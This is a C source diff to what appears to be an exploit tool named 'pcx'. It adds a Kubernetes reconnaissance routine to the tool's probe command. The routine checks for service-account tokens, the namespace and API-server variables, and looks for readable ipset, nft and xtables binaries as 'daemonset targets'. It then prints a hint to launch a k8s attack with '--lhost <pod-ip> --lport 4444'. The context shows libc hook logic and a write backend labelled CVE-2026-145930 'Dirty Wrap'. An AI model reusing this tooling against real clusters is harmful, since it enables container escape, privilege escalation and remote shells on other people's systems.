@@ -1606,6 +1606,42 @@ static uint16_t port_to_be(int port)
 /* Commands                                                            */
 /* ------------------------------------------------------------------ */
 
+static void probe_environment(void)
+{
+    int sa = (access("/var/run/secrets/kubernetes.io/serviceaccount/token", R_OK) == 0);
+    const char *kh = getenv("KUBERNETES_SERVICE_HOST");
+    const char *kp = getenv("KUBERNETES_SERVICE_PORT");
+    char ns[64] = "";
+    FILE *f = fopen("/var/run/secrets/kubernetes.io/serviceaccount/namespace", "r");
+    if (f) {
+        if (fgets(ns, sizeof(ns), f)) {
+            char *nl = strchr(ns, '\n');
+            if (nl) *nl = 0;
+        }
+        fclose(f);
+    }
+    if (sa || (kh && *kh)) {
+        printf("environment          : kubernetes pod");
+        if (ns[0]) printf(" (namespace=%s)", ns);
+        if (sa) printf(" serviceaccount=present");
+        if (kh && *kh) printf(" apiserver=%s:%s", kh, kp ? kp : "?");
+        printf("\n");
+        printf("k8s daemonset targets: ");
+        int cnt = 0;
+        for (int i = 0; k8s_default_targets[i]; i++) {
+            if (access(k8s_default_targets[i], R_OK) == 0) {
+                printf("%s%s", cnt ? ", " : "", k8s_default_targets[i]);
+                cnt++;
+            }
+        }
+        if (!cnt) printf("none (ipset/nft/xtables-* not found)");
+        printf("\n");
+        printf("k8s hint             : pcx k8s --lhost <pod-ip> --lport 4444\n");
+    } else {
+        printf("environment          : not kubernetes (no serviceaccount env/files)\n");
+    }
+}
+
 static int cmd_probe(int argc, char **argv)
 {
     const char *libc_opt = NULL;
@@ -1631,6 +1667,7 @@ static int cmd_probe(int argc, char **argv)
     printf("prologue             : %s ; hook_len=%d\n", prologue_name(L.prologue_kind), L.hook_len);
     if (L.prologue_kind == PROLOGUE_OLD_CMPB)
         printf("__libc_single_threaded: 0x%llx\n", (unsigned long long)L.single_thr_va);
+    probe_environment();
     printf("\nwrite backends:\n");
     if (dw_probe() == 0)
         printf("  %s%-10s%s %sCVE-2026-145930 (Dirty Wrap)%s : %savailable%s\n",
